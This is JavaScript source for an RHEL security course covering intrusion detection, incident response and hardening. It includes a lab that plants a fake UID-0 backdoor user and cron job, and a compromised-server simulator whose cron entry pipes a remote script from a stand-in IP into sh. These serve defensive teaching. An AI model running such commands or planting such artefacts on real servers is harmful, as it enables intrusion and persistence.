+- {{rpm -Va}} verify all installed packages against the RPM database. Flag {{5}} = file checksum changed, {{S}} size, {{T}} time. A changed {{/usr/bin/ps}} or {{ss}} is a classic rootkit sign. (Config files like nginx.conf marked {{c}} change legitimately.)
+- {{find -newermt "3 days ago"}} files modified after that date.
+- {{lastb}} failed logins; {{last -ai}} history with source IP.
+`,
+labs:String.raw`
+Safe lab: on your practice VM, simulate an intrusion yourself so you learn what it looks like.
+~~~ bash
+# (practice VM only) create "attacker" artefacts
+sudo useradd -o -u 0 -g 0 -M -s /bin/bash sysbackup         # fake UID-0 backdoor user
+echo "* * * * * root echo hacked >> /tmp/.h" | sudo tee /etc/cron.d/updater
+sudo cp /bin/sleep /dev/shm/kworkerds && sudo chmod +x /dev/shm/kworkerds
+nohup /dev/shm/kworkerds 600 >/dev/null 2>&1 &
+# now HUNT using the detection commands above. Find all 4 and remove them.
+sudo userdel sysbackup ; sudo rm /etc/cron.d/updater ; pkill kworkerds ; sudo rm /dev/shm/kworkerds
+~~~
+`,
+labChecks:['Create the 4 fake artefacts and find each with a command','Complete the Practice Terminal compromised drill and find all clues','Create baseline lists (SUID, listening ports, enabled services, users) on a CLEAN server','Explain why /proc/PID/exe matters'],
+mistakes:String.raw`
+- Trusting {{ps}} and {{ss}} output on a root-compromised server: attackers can replace them. Use {{rpm -V procps-ng iproute}} or boot from a clean rescue image.
+- Killing the process but leaving the cron job that restarts it 1 minute later.
+- Rebooting before collecting evidence.
+- Having no baseline, so you cannot tell new from normal. **Save a baseline of a healthy server.**
+- Only looking at SSH. Many breaches come through the web app or an open database port.
+`,
+interview:[
+['A server shows 100% CPU. How do you check if it is hacked?','ps aux --sort=-%cpu to find the process, ls -l /proc/PID/exe for its binary, ss -tnp for its connections, check cron/systemd for persistence, review /var/log/secure and last.'],
+['What are common persistence mechanisms?','Cron jobs, systemd units/timers, SSH authorized_keys, new users or UID-0 accounts, modified shell profiles, ld.so.preload.'],
+['How does rpm -Va help?','It compares installed files with the package database; changed checksums of system binaries indicate tampering.'],
+['Why check /tmp, /var/tmp and /dev/shm?','They are world-writable, so attackers drop and run tools there.'],
+['Why is a baseline important?','You can diff current state against known-good state (users, SUID files, ports, services) to spot changes quickly.']],
+assignment:String.raw`
+1. Create a {{baseline.sh}} script that saves users, SUID list, listening ports and enabled services of a clean server.
+2. Complete the Practice Terminal compromised drill and write the finding list in your own words.
+3. Write your own one-page "Am I hacked?" checklist you can run in 5 minutes.
+`,
+quiz:[
+{q:'Which is a strong sign of a crypto-miner?',o:['High disk free space','Unknown process using ~100% CPU and an outbound connection','Low RAM use','New man pages'],a:1,w:'Miners burn CPU and connect to a pool.'},
+{q:'/proc/PID/exe shows (deleted). Meaning?',o:['Normal','Binary was removed but still running (suspicious)','Kernel thread','Zombie'],a:1,w:'Malware often deletes its file after start.'},
+{q:'Before cleaning a suspected server you should...',o:['Reboot immediately','Snapshot the disk and save volatile data','Delete /tmp','Disable logs'],a:1,w:'Preserve evidence first.'},
+{q:'rpm -Va flag 5 means...',o:['Port 5','File checksum differs from package','5 users','5 MB'],a:1,w:'MD5/SHA digest mismatch.'}]},
+
+/* ---------------------------------------------------------------- D10 */
+{id:'d10',mod:'Security: Response',day:10,title:'Incident Response: Fix a Hacked Server in Minutes',time:'90 min',
+videos:[['Search YouTube: incident response linux server compromised','https://www.youtube.com/results?search_query=linux+incident+response+compromised+server+walkthrough'],['IBM Cloud VPC docs: security groups and snapshots','https://cloud.ibm.com/docs/vpc']],
+intro:String.raw`
+## The incident response cycle
+1. **Detect** (Day 9). 2. **Contain**: stop it spreading. 3. **Preserve evidence**. 4. **Eradicate**: remove the attacker. 5. **Recover**: restore clean service. 6. **Learn**: post-mortem and prevention.
+
+## Decision rule
+- Only an **unprivileged** user or app was compromised (for example a website shell as user nginx), and you are sure: clean, patch, rotate secrets.
+- **Root was compromised** or you are unsure: **rebuild**. On IBM Cloud VPC this is fast because you can create a new RHEL VSI from your documented build and restore data.
+- This is why you need **backups and a documented build** BEFORE an incident (MySQL dumps to IBM COS, volume snapshots, a script that builds the server).
+`,
+concept:String.raw`
+## Your emergency card (the first 40 minutes)
+${''}
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+# Containment toolbox
+sudo firewall-cmd --add-rich-rule='rule family="ipv4" source address="203.0.113.77" drop'
+w ; sudo pkill -KILL -t pts/1                       # kick a logged-in intruder
+sudo usermod -L baduser ; sudo chage -E0 baduser    # lock + expire account
+sudo systemctl disable --now evil.service
+sudo systemctl mask evil.service                    # cannot be started again
+
+# Eradication
+sudo crontab -u USER -r                             # remove a user's crontab (after saving a copy)
+sudo sed -i '/attacker-key-comment/d' ~USER/.ssh/authorized_keys
+sudo chattr -i FILE                                 # attackers sometimes make files immutable
+sudo rpm -V procps-ng iproute openssh-server        # verify key packages
+sudo dnf reinstall -y procps-ng iproute             # restore tampered binaries
+sudo dnf update -y --security
+
+# Recovery of MySQL data from backup (clean new server)
+mysql -u root -p < backup-before-incident.sql
+~~~
+### Options explained
+- {{pkill -KILL -t pts/1}} send signal 9 to everything on terminal pts/1 (the intruder's session).
+- {{usermod -L}} lock the password; {{chage -E0}} expire the account today so even key login is blocked.
+- {{systemctl mask}} links the unit to /dev/null so nothing can start it. {{disable --now}} only stops and stops auto-start.
+- {{chattr -i}} remove immutable flag. {{lsattr FILE}} to see flags.
+- {{dnf reinstall}} puts back original package files over modified ones.
+!! If you cannot trust the system, none of these results can be fully trusted either. Prefer rebuild and restore for root-level compromise.
+`,
+labs:String.raw`
+Run a full fire drill on a practice VSI or VM:
+1. Use the Day 9 lab to plant 4 artefacts.
+2. Start a timer. Execute the emergency card in order: snapshot, evidence, contain, find persistence, remove.
+3. Write the timeline: when detected, when contained, when clean.
+4. Target: **contain within 10 minutes**, fully clean within 40.
+5. Then do a second drill: destroy the VSI, create a new one from your build notes and restore a database backup. Record how long that takes.
+`,
+labChecks:['Complete the fire drill and record times','Practise the IBM Cloud steps: snapshot a volume, edit security group, detach floating IP','Restore a MySQL dump to a new server','Write a one-page post-mortem template'],
+mistakes:String.raw`
+- Panic deleting before saving evidence.
+- Cleaning only the visible malware and not rotating passwords/keys.
+- Re-using the compromised server for "temporary" production.
+- Restoring a backup that already contains the backdoor (always restore from BEFORE the intrusion date).
+- Not telling management/customers when personal data may be exposed (follow your company and legal policy).
+- No tested backup. A backup you never restored is not a backup.
+`,
+interview:[
+['What are the first three things you do on a hacked server?','Preserve evidence (snapshot, volatile data), contain (block IP/security group, kill sessions), then identify persistence.'],
+['When do you rebuild instead of clean?','When root may be compromised or you cannot prove the scope. Rebuild from a clean image and restore data from a pre-incident backup.'],
+['Why not reboot immediately?','It destroys running-process and memory evidence and can trigger malware persistence.'],
+['What must you rotate after a compromise?','All passwords, SSH keys, DB credentials, API tokens, JWT secrets, cloud keys, certificates private keys if exposed.'],
+['How does IBM Cloud VPC help response?','Security groups isolate instantly, volume snapshots preserve evidence, and new VSIs can be provisioned quickly from a standard build.']],
+assignment:String.raw`
+1. Write your company-specific runbook (one page): who to call, which security group to change, where backups are, how to rebuild each of the 3 servers.
+2. Run the full drill and measure containment and recovery time.
+3. Do a MySQL restore test to a fresh VM and verify row counts.
+`,
+quiz:[
+{q:'Safest approach after root compromise?',o:['Clean in place and continue','Rebuild from clean image and restore data','Reboot','Change only the root password'],a:1,w:'You cannot fully trust a root-compromised OS.'},
+{q:'First action before touching the machine?',o:['Reboot','Snapshot / preserve evidence','Delete cron','Update packages'],a:1,w:'Evidence first.'},
+{q:'Which cuts all traffic including your SSH?',o:['firewall-cmd --panic-on','firewall-cmd --reload','ss -tulpn','systemctl status'],a:0,w:'Panic mode drops everything.'},
+{q:'Backups should come from...',o:['After the intrusion','Before the intrusion date, and tested','Any date','The compromised server only'],a:1,w:'Otherwise you restore the backdoor.'}]},
+
+/* ---------------------------------------------------------------- D11 */
+{id:'d11',mod:'Security: Prevention',day:11,title:'Hardening Checklist for the Web, App and DB Servers',time:'120 min',
+videos:[['Red Hat security hardening guide (RHEL 9)','https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9/html/security_hardening/index'],['Search YouTube: RHEL 9 server hardening fail2ban auditd','https://www.youtube.com/results?search_query=rhel+9+server+hardening+fail2ban+auditd+aide'],['CIS Benchmarks (free download, registration)','https://www.cisecurity.org/cis-benchmarks']],
+intro:String.raw`
+## Principles
+1. **Least exposure:** only needed ports, only from needed sources.
+2. **Least privilege:** services run as their own users, admins use sudo, keys not passwords.
+3. **Patch fast:** most attacks use known, already-fixed bugs.
+4. **Detect:** logs, audit rules, integrity checks, alerts.
+5. **Recover:** tested backups and a rebuild plan.
+6. **Defense in depth:** cloud security group + firewalld + SELinux + app config. When one fails, others hold.
+
+## IBM Cloud VPC layout (secure by design)
+~~~ text
+Internet --> [Floating IP] --> WEB VSI (public subnet): 80,443 open; SSH from admin IPs only
+                                  |  private network
+                                  v
+                              APP VSI (private subnet): 8080 only from WEB; Redis on localhost
+                                  |
+                                  v
+                              DB VSI (private subnet): 3306, 8123, 9000 only from APP; NO floating IP
+Admin access: VPN or bastion, never direct to APP/DB.
+Use a public gateway only if private servers need outbound updates.
+~~~
+`,
+concept:String.raw`
+## Checklist A: every RHEL server
+~~~ bash
+# 1 Patch and automate security updates
+sudo dnf update -y
+sudo dnf install -y dnf-automatic
+sudo sed -i 's/^apply_updates.*/apply_updates = yes/' /etc/dnf/automatic.conf
+sudo systemctl enable --now dnf-automatic-install.timer
+sudo dnf updateinfo list security
+
+# 2 Users and SSH: Day 3 and Day 5 (keys only, no root, AllowUsers)
+
+# 3 Firewall and SELinux: Day 6 and Day 7 (enforcing, minimal ports)
+
+# 4 Remove what you do not need
+sudo ss -tulpn ; sudo systemctl disable --now cockpit.socket   # if unused
+
+# 5 Brute-force protection (needs EPEL repo)
+sudo dnf install -y epel-release
+sudo dnf install -y fail2ban fail2ban-firewalld
+sudo tee /etc/fail2ban/jail.d/sshd.local <<'EOF'
+[sshd]
+enabled = true
+maxretry = 4
+findtime = 10m
+bantime = 1h
+EOF
+sudo systemctl enable --now fail2ban
+sudo fail2ban-client status sshd
+
+# 6 Audit critical files (auditd is in RHEL)
+sudo tee /etc/audit/rules.d/hardening.rules <<'EOF'
+-w /etc/passwd -p wa -k identity
+-w /etc/shadow -p wa -k identity
+-w /etc/sudoers -p wa -k sudo_changes
+-w /etc/ssh/sshd_config -p wa -k sshd_config
+-w /root/.ssh -p wa -k root_ssh
+EOF
+sudo augenrules --load
+sudo ausearch -k identity -ts today
+
+# 7 File integrity (AIDE)
+sudo dnf install -y aide
+sudo aide --init && sudo mv /var/lib/aide/aide.db.new.gz /var/lib/aide/aide.db.gz
+sudo aide --check
+
+# 8 Time and logs
+sudo timedatectl set-timezone UTC ; sudo systemctl enable --now chronyd
+~~~
+### Options explained
+- {{fail2ban}} watches logs and bans IPs: {{maxretry}} failures within {{findtime}} gives a ban of {{bantime}}. Check with {{fail2ban-client status sshd}}; unban with {{fail2ban-client set sshd unbanip IP}}. Do not ban yourself: add your IP to {{ignoreip}}.
+- {{auditd -w FILE -p wa -k KEY}} watch a file for **w**rite and **a**ttribute changes and tag events with a key to search later.
+- {{aide --init}} builds the baseline database of file hashes; {{aide --check}} compares. Initialize on a CLEAN server and keep a copy of the database off the server.
+- {{dnf-automatic}} downloads/applies updates by timer. Test on a non-production server first and schedule reboots for kernel updates.
+`,
+why:'',
+commands:String.raw`
+## Checklist B: web server (Nginx + SSL)
+~~~ nginx
+# /etc/nginx/nginx.conf (http block)
+server_tokens off;
+limit_req_zone $binary_remote_addr zone=perip:10m rate=10r/s;
+ssl_protocols TLSv1.2 TLSv1.3;
+
+# in each server block
+server {
+    listen 443 ssl;
+    server_name example.com;
+    add_header X-Content-Type-Options nosniff always;
+    add_header X-Frame-Options SAMEORIGIN always;
+    add_header Strict-Transport-Security "max-age=31536000" always;
+    limit_req zone=perip burst=20 nodelay;
+    location ~ /\.(?!well-known) { deny all; }     # block .env .git
+}
+~~~
+- Test with {{sudo nginx -t}} then {{sudo systemctl reload nginx}}. Keep private keys at mode 600. Renew certificates automatically ({{certbot renew}} timer).
+- Never leave {{.git}}, {{.env}}, backups ({{*.sql}}, {{*.zip}}) inside the web root.
+
+## Checklist C: app server (Docker, Spring Boot, Redis)
+- Never expose the Docker socket or port 2375. Never run containers with {{--privileged}} or mount {{/}} unless unavoidable.
+- Run containers as non-root ({{USER}} in the Dockerfile), read-only filesystem where possible, pin image versions, scan images.
+- Publish ports to private or localhost only: {{-p 127.0.0.1:8080:8080}}.
+- Redis: {{bind 127.0.0.1}}, {{requirepass}} strong, {{protected-mode yes}}, rename or disable dangerous commands.
+- Spring Boot: secrets in environment/secret store, not in Git; disable unneeded Actuator endpoints; keep dependencies patched.
+- Limit container logs: {{--log-opt max-size=10m --log-opt max-file=3}}.
+
+## Checklist D: database server (MySQL + ClickHouse)
+- {{bind-address}} = private IP only; no floating IP; allow 3306/8123/9000 only from APP VSI.
+- Remove anonymous users and test DB: {{mysql_secure_installation}}.
+- One DB user per application with only needed privileges; never the app as root.
+- Strong passwords, TLS between app and DB if traffic crosses subnets.
+- Encrypted, tested, off-server backups (dump to IBM COS) plus volume snapshots; practise restore.
+`,
+labs:String.raw`
+Harden your practice VM end-to-end and prove it:
+~~~ bash
+sudo ss -tulpn                                     # note every listening port
+sudo firewall-cmd --list-all                       # matches the need?
+sudo sshd -T | grep -E "permitroot|passwordauth"
+getenforce
+sudo fail2ban-client status sshd
+sudo aide --check | head
+sudo ausearch -k identity -ts today | head
+~~~
+From your laptop run {{nmap -Pn VM_IP}} (only against your own practice VM) and confirm only the intended ports answer.
+`,
+labChecks:['Apply Checklist A on a practice VM','Trigger a fail2ban ban with wrong SSH attempts and unban','Create an AIDE baseline and detect a changed file','Verify exposed ports from outside with nmap on your own VM','Write the security group rules for the 3 VSIs'],
+mistakes:String.raw`
+- Hardening in production first and breaking the site. Test on a clone.
+- fail2ban banning your own office IP.
+- Enabling auto-updates but never rebooting after kernel updates.
+- Opening a port "temporarily" and never closing it.
+- Hardening the OS but leaving a weak WordPress/app password or old library.
+- Keeping backups on the same server.
+`,
+interview:[
+['Name 5 hardening steps for a new RHEL server.','Patch and auto-update, key-only SSH with no root login, firewalld minimal ports, SELinux enforcing, fail2ban, auditd/AIDE, remove unused services.'],
+['How do you protect MySQL?','Private subnet only, bind to private IP, firewall/security group from app server only, least-privilege DB users, strong passwords, TLS, tested backups.'],
+['How do you protect Redis?','Bind localhost or private network, requirepass, protected-mode, never publish 6379 to the internet.'],
+['What is defense in depth?','Multiple independent layers (security group, firewall, SELinux, app settings) so one failure is not fatal.'],
+['What does AIDE do?','Builds a hash baseline of files and reports changes, detecting tampering.']],
+assignment:String.raw`
+1. Create three security-group rule tables (web, app, db) with source, port, protocol and reason.
+2. Turn Checklist A into a single shell script {{harden-rhel.sh}} (idempotent, tested on a VM).
+3. Schedule a monthly "security review" calendar item: patch status, users, keys, open ports, backup restore test.
+`,
+quiz:[
+{q:'Who should be able to reach MySQL 3306?',o:['Everyone','Only the application server','Only root','The internet via floating IP'],a:1,w:'DB tier is reachable only from the app tier.'},
+{q:'What does fail2ban do?',o:['Encrypts disks','Bans IPs after repeated failures found in logs','Updates packages','Creates users'],a:1,w:'It blocks brute-force sources.'},
+{q:'Best protection for Redis?',o:['Public port with no password','Bind private/localhost with password','Disable SELinux','Run as root'],a:1,w:'Never expose Redis publicly.'},
+{q:'Where should backups live?',o:['Same disk','Off-server, tested','Web root','/tmp'],a:1,w:'A backup must survive the server.'}]}
+];
+
+/* ---------------- fix up: D10 uses EMERGENCY ---------------- */
+LESSONS.find(l=>l.id==='d10').concept = '## Your emergency card (first 40 minutes)\n' + EMERGENCY;
+
+/* ================= ROADMAP ================= */
+const ROADMAP = [
+['Module 1: Linux Fundamentals','d1,d2','Architecture, filesystem, commands, text processing'],
+['Module 2: Users and Permissions','d3,d4,d5','Users, sudo, permissions, ACL, umask, SSH keys'],
+['Module 3: Process and Service Management','d8 (logs) + next','ps, top, kill, systemctl, unit files, journalctl'],
+['Module 4: Package Management','next','dnf, rpm, repos, updates'],
+['Module 5: Networking','next','IP, subnetting, DNS, routing, nmcli, ss, dig'],
+['Module 6: Storage','next','Partitions, XFS, fstab, LVM, disk expansion'],
+['Module 7: Security','d6,d7 + d5,d9,d10,d11','firewalld, SELinux, SSH hardening, detection, response, hardening'],
+['Module 8: Automation','next','Bash, cron, backups, logrotate'],
+['Module 9: Nginx','next','Server blocks, reverse proxy, 502/504'],
+['Module 10: SSL and HTTPS','next','Certbot, wildcard, renewal'],
+['Module 11: DNS and Domain Migration','next','Records, SPF/DKIM/DMARC, TTL, cutover, rollback'],
+['Module 12: Production Troubleshooting','d8 + next','CPU, RAM, disk, network, Docker logs, incidents'],
+['IBM Cloud VPC','next','VPC, subnets, security groups, ACLs, floating IP, VSIs, block storage, snapshots, monitoring']];
+const PROJECTS = ['Install and administer a RHEL server','Users, permissions, SSH and firewall','Disk partitions, filesystems and LVM','Nginx with multiple websites','Reverse proxy and SSL certificates','Spring Boot app in Docker','DNS and test domain migration','Provision three IBM Cloud RHEL VSIs','Private networking and security','Classic-to-VPC migration: DB backup, restore, DNS cutover, rollback'];
+
+/* ================= TERMINAL SIMULATOR ================= */
+const SIM = {
+ common:{
+  'whoami':'ops','pwd':'/home/ops','hostname':'web01','id':'uid=1001(ops) gid=1001(ops) groups=1001(ops),10(wheel) context=unconfined_u:unconfined_r:unconfined_t:s0-s0:c0.c1023',
+  'ls':'Desktop  Documents  backup  notes.txt','ls -l':'total 8\ndrwxr-xr-x. 2 ops ops 6 Dec 10 09:00 backup\n-rw-r--r--. 1 ops ops 42 Dec 12 14:21 notes.txt',
+  'ls -la':'total 20\ndrwx------. 4 ops ops  120 Dec 16 10:00 .\ndrwxr-xr-x. 3 root root  20 Dec  1 09:00 ..\n-rw-------. 1 ops ops 1204 Dec 16 09:58 .bash_history\ndrwx------. 2 ops ops   48 Dec  1 09:10 .ssh\ndrwxr-xr-x. 2 ops ops    6 Dec 10 09:00 backup\n-rw-r--r--. 1 ops ops   42 Dec 12 14:21 notes.txt',
+  'cat /etc/os-release':'NAME="Red Hat Enterprise Linux"\nVERSION="9.4 (Plow)"\nID="rhel"\nID_LIKE="fedora"\nVERSION_ID="9.4"\nPLATFORM_ID="platform:el9"\nPRETTY_NAME="Red Hat Enterprise Linux 9.4 (Plow)"',
+  'uname -r':'5.14.0-427.13.1.el9_4.x86_64','uname -a':'Linux web01 5.14.0-427.13.1.el9_4.x86_64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux',
+  'hostnamectl':' Static hostname: web01\n       Icon name: computer-vm\n  Operating System: Red Hat Enterprise Linux 9.4 (Plow)\n            Kernel: Linux 5.14.0-427.13.1.el9_4.x86_64\n      Architecture: x86-64\n   Virtualization: kvm',
+  'free -h':'               total        used        free      shared  buff/cache   available\nMem:           7.5Gi       1.1Gi       5.2Gi        18Mi       1.2Gi       6.1Gi\nSwap:          2.0Gi          0B       2.0Gi',
+  'df -h':'Filesystem      Size  Used Avail Use% Mounted on\n/dev/vda4        40G  6.1G   34G  16% /\n/dev/vda2       960M  240M  721M  25% /boot\ntmpfs           3.8G     0  3.8G   0% /dev/shm',
+  'ip a':'1: lo: <LOOPBACK,UP> mtu 65536\n    inet 127.0.0.1/8 scope host lo\n2: eth0: <BROADCAST,MULTICAST,UP> mtu 1500\n    inet 10.0.1.12/24 brd 10.0.1.255 scope global eth0',
+  'systemctl status sshd':'● sshd.service - OpenSSH server daemon\n     Loaded: loaded (/usr/lib/systemd/system/sshd.service; enabled)\n     Active: active (running) since Mon 2026-12-14 08:00:11 UTC; 2 days ago\n   Main PID: 912 (sshd)',
+  'getenforce':'Enforcing'
+ },
+ healthy:{
+  'uptime':' 10:56:02 up 12 days,  2:14,  1 user,  load average: 0.08, 0.05, 0.01',
+  'w':' 10:56:05 up 12 days,  1 user,  load average: 0.08, 0.05, 0.01\nUSER     TTY      FROM             LOGIN@   IDLE   WHAT\nops      pts/0    198.51.100.10    10:50    0.00s  w',
+  'last -ai | head':'ops      pts/0        Tue Dec 16 10:50   still logged in   198.51.100.10\nops      pts/0        Mon Dec 15 09:12 - 17:40  (08:28)     198.51.100.10',
+  'ps aux --sort=-%cpu | head -5':'USER   PID %CPU %MEM COMMAND\nmysql  881  1.2 14.0 /usr/sbin/mysqld\nnginx 1033  0.3  0.4 nginx: worker process\nroot   770  0.1  0.2 /usr/sbin/NetworkManager\nops   2101  0.0  0.1 -bash',
+  'ss -tnp':'State  Local Address:Port   Peer Address:Port  Process\nESTAB  10.0.1.12:22        198.51.100.10:51234 users:(("sshd",pid=2090,fd=4))',
+  'ss -tulpn':'Netid State  Local Address:Port  Process\ntcp   LISTEN 0.0.0.0:22          users:(("sshd",pid=912))\ntcp   LISTEN 0.0.0.0:80          users:(("nginx",pid=1030))\ntcp   LISTEN 0.0.0.0:443         users:(("nginx",pid=1030))',
+  'sudo crontab -l':'no crontab for root',
+  'cat ~/.ssh/authorized_keys':'ssh-ed25519 AAAAC3Nza...Qx7 ops@office-laptop',
+  'sudo find /tmp /var/tmp /dev/shm -type f -executable':'(no output)',
+  'sudo grep "Failed password" /var/log/secure | tail -3':'Dec 16 04:11:02 web01 sshd[3111]: Failed password for invalid user admin from 198.51.100.200 port 40022 ssh2\nDec 16 04:11:05 web01 sshd[3113]: Failed password for invalid user test from 198.51.100.200 port 40030 ssh2',
+  "awk -F: '$3==0{print $1}' /etc/passwd":'root',
+  'sudo rpm -Va | head':'(no output for system binaries; only config files, e.g.)\n.M.......  c /etc/ssh/sshd_config',
+  'firewall-cmd --list-all':'public (active)\n  interfaces: eth0\n  services: http https ssh\n  ports:\n  rich rules:',
+  'sudo cat /etc/ld.so.preload':'cat: /etc/ld.so.preload: No such file or directory',
+  'sudo ls /etc/cron.d':'0hourly  raid-check'
+ },
+ bad:{
+  'uptime':' 10:56:02 up 3 days,  1:02,  2 users,  load average: 4.31, 4.27, 4.10',
+  'w':' 10:56:05 up 3 days,  2 users,  load average: 4.31, 4.27, 4.10\nUSER     TTY      FROM             LOGIN@   IDLE   WHAT\nops      pts/0    198.51.100.10    10:50    0.00s  w\ndeploy   pts/1    203.0.113.77     03:12    7:43m  -bash',
+  'last -ai | head':'deploy   pts/1        Tue Dec 16 03:12   still logged in   203.0.113.77\nroot     pts/1        Tue Dec 16 03:02 - 03:12  (00:10)     198.51.100.23\nops      pts/0        Tue Dec 16 10:50   still logged in   198.51.100.10',
+  'ps aux --sort=-%cpu | head -5':'USER   PID  %CPU %MEM COMMAND\nroot  2231 389.0  8.2 ./kworkerds --donate-level 1 -o pool.example.invalid:443\nmysql  881   1.2 14.0 /usr/sbin/mysqld\nnginx 1033   0.3  0.4 nginx: worker process\ndeploy 2290  0.0  0.1 -bash',
+  'ss -tnp':'State  Local Address:Port   Peer Address:Port  Process\nESTAB  10.0.1.12:22        198.51.100.10:51234 users:(("sshd",pid=2090,fd=4))\nESTAB  10.0.1.12:22        203.0.113.77:60112  users:(("sshd",pid=2288,fd=4))\nESTAB  10.0.1.12:48222     192.0.2.50:443      users:(("kworkerds",pid=2231,fd=5))',
+  'ss -tulpn':'Netid State  Local Address:Port  Process\ntcp   LISTEN 0.0.0.0:22          users:(("sshd",pid=912))\ntcp   LISTEN 0.0.0.0:80          users:(("nginx",pid=1030))\ntcp   LISTEN 0.0.0.0:443         users:(("nginx",pid=1030))\ntcp   LISTEN 0.0.0.0:6379        users:(("redis-server",pid=2300))\ntcp   LISTEN 0.0.0.0:3306        users:(("mysqld",pid=881))',
+  'sudo crontab -l':'*/5 * * * * curl -s http://198.51.100.99/x.sh | sh',
+  'cat ~/.ssh/authorized_keys':'ssh-ed25519 AAAAC3Nza...Qx7 ops@office-laptop\nssh-rsa AAAAB3Nza...zz9 backup@kali',
+  'sudo find /tmp /var/tmp /dev/shm -type f -executable':'/dev/shm/.x/kworkerds\n/tmp/.X11-unix/kworkerds\n/tmp/.X11-unix/x.sh',
+  'sudo grep "Failed password" /var/log/secure | tail -3':'Dec 16 03:01:58 web01 sshd[2204]: Failed password for root from 198.51.100.23 port 51002 ssh2\nDec 16 03:02:01 web01 sshd[2206]: Failed password for root from 198.51.100.23 port 51010 ssh2\nDec 16 03:02:04 web01 sshd[2208]: Accepted password for root from 198.51.100.23 port 51018 ssh2',
+  "awk -F: '$3==0{print $1}' /etc/passwd":'root\nsysbackup',
+  'sudo rpm -Va | head':'S.5....T.    /usr/bin/ps\nS.5....T.    /usr/sbin/ss\n.M.......  c /etc/ssh/sshd_config',
+  'getenforce':'Disabled',
+  'firewall-cmd --list-all':'public (active)\n  interfaces: eth0\n  services: http https ssh\n  ports: 6379/tcp 3306/tcp\n  rich rules:',
+  'sudo cat /etc/ld.so.preload':'/usr/local/lib/libprocesshider.so',
+  'sudo ls /etc/cron.d':'0hourly  raid-check  updater'
+ }
+};
+const CLUES = ['A second user "deploy" is logged in from an unknown IP (w, last)','Root logged in successfully right after repeated failed passwords: SSH brute force succeeded (secure log)','Process kworkerds uses ~389% CPU, and runs from a hidden/odd place: crypto miner (ps)','It has an outbound connection to an external IP on 443: mining pool/C2 (ss -tnp)','Cron job downloads and runs a script every 5 minutes: persistence (crontab -l)','Extra SSH key "backup@kali" in authorized_keys (persistence)','Executables in /dev/shm and /tmp: attacker tools (find)','Account "sysbackup" with UID 0: backdoor root user','ps and ss binaries modified (rpm -Va): rootkit-style tampering, plus /etc/ld.so.preload hides processes','Redis 6379 and MySQL 3306 opened to the world, and SELinux is Disabled: how/why it was easy'];
+
+/* ================= VIEWS ================= */
+const view=document.getElementById('view'), nav=document.getElementById('nav');
+function progressPct(){ const n=LESSONS.length; let d=0; LESSONS.forEach(l=>{ if(isDone(l.id)) d++; }); return Math.round(d/n*100); }
+function isDone(id){ const s=store[id]; return !!(s && s.video && s.lab && s.asg && s.score!==null); }
+function buildNav(cur){
+  let h='<a href="#/" class="'+(cur==='home'?'on':'')+'">🏠 Start here</a>';
+  let lastMod='';
+  LESSONS.forEach(l=>{ if(l.mod!==lastMod){h+='<h4>'+esc(l.mod)+'</h4>';lastMod=l.mod;}
+    h+='<a href="#/lesson/'+l.id+'" class="'+(cur===l.id?'on ':'')+(isDone(l.id)?'done':'')+'">Day '+l.day+': '+esc(l.title)+'</a>'; });
+  h+='<h4>My study plan</h4>';
+  h+='<a href="#/plan" class="'+(cur==='plan'?'on':'')+'">📅 Study plan and 60-day schedule</a>';
+  h+='<a href="#/videos" class="'+(cur==='videos'?'on':'')+'">🎬 Video section</a>';
+  h+='<h4>Practice and tools</h4>';
+  h+='<a href="#/lab" class="'+(cur==='lab'?'on':'')+'">⌨ Practice Terminal and Hack Drill</a>';
+  h+='<a href="#/emergency" class="'+(cur==='emergency'?'on':'')+'">🚨 Emergency card: I am hacked</a>';
+  h+='<a href="#/tracker" class="'+(cur==='tracker'?'on':'')+'">📊 Learning tracker</a>';
+  h+='<a href="#/roadmap" class="'+(cur==='roadmap'?'on':'')+'">🗺 Full roadmap and projects</a>';
+  nav.innerHTML=h; document.getElementById('topProg').textContent='Progress '+progressPct()+'%';
+}
+function home(){
+  buildNav('home');
+  view.innerHTML='<h2>Learn RHEL administration and protect your servers</h2>'+
+  '<p>A step-by-step course from zero to production, built for a three-server design on <strong>IBM Cloud VPC</strong>: Web (Nginx), Application (Docker, Spring Boot, Redis) and Database (MySQL, ClickHouse). Each day covers one topic with theory, commands with every option explained, hands-on labs, interview questions, an assignment and a quiz.</p>'+
+  '<div class="card"><strong>Your progress</strong><div class="bar"><i style="width:'+progressPct()+'%"></i></div>'+progressPct()+'% of available lessons complete. Progress is saved in this browser only.</div>'+
+  '<div class="card"><strong>Rules of this course</strong><ul><li>Practise ONLY on a VM or a test VSI. Never experiment on production.</li><li>Do not move to the next day until you score at least 3/4 on the quiz and finish the lab.</li><li>This is a public page: never put real passwords, keys, IP addresses or domain names of your company in notes you publish.</li></ul></div>'+
+  '<h3>Start learning</h3><div class="grid">'+LESSONS.map(l=>'<a class="card" href="#/lesson/'+l.id+'"><span class="tag">Day '+l.day+'</span><span class="tag">'+l.time+'</span><br><strong>'+esc(l.title)+'</strong><br><small style="color:var(--mute)">'+esc(l.mod)+'</small></a>').join('')+'</div>'+
+  '<h3>Your plan</h3><p><a class="b" href="#/plan">Study plan</a> <a class="b alt" href="#/videos">Video section</a></p><h3>Security quick links</h3><p><a class="b" href="#/lab">Hack drill</a> <a class="b alt" href="#/emergency">Emergency card</a> <a class="b alt" href="#/roadmap">Roadmap</a></p>'+
+  '<p style="color:var(--mute);font-size:14px">Video lessons: use your StarAgile class and the Red Hat RH124/RH134 material as the main source. Each lesson lists the matching class and a search link; verify the exact video yourself and mark it done in the lesson.</p>';
+}
+function lesson(id){
+  const l=LESSONS.find(x=>x.id===id); if(!l){home();return;} buildNav(id);
+  const s=st(id), i=LESSONS.indexOf(l);
+  let h='<span class="tag">'+esc(l.mod)+'</span><span class="tag">Day '+l.day+'</span><span class="tag">'+l.time+'</span><h2>'+esc(l.title)+'</h2>';
+  h+='<h3>1. Video lesson</h3><ul>'+l.videos.map(v=>'<li>'+(v[1]?'<a href="'+v[1]+'" target="_blank" rel="noopener">'+esc(v[0])+'</a>':esc(v[0]))+'</li>').join('')+'</ul>';
+  h+=''+vidRow('lesson-'+l.id,'My chosen video for this lesson','Paste the exact StarAgile / RH124 / other video link you are watching.',l.videos[0][0].replace(/^Search YouTube: /,'')+' '+l.title);
+  h+='<h3>2. Introduction and concept</h3>'+md(l.intro);
+  h+=md(l.concept);
+  if(l.why) h+=md(l.why);
+  h+='<h3>3. Commands, syntax and options</h3>'+md(l.commands);
